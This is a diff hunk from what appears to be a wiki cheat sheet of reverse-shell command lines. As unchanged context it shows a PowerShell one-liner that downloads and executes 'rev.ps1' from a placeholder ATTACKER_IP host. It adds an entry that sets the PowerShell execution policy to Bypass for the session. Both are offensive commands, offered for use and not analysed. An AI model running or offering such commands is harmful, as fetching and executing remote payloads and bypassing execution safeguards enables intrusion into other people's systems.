@@ -336,6 +336,10 @@
 
     powershell -v 2 -command "IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/rev.ps1')"
 
+⭕ Change execution policy for this session 🔑 **Privileges:** UserLand
+
+    Set-ExecutionPolicy Bypass -Scope Process
+
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
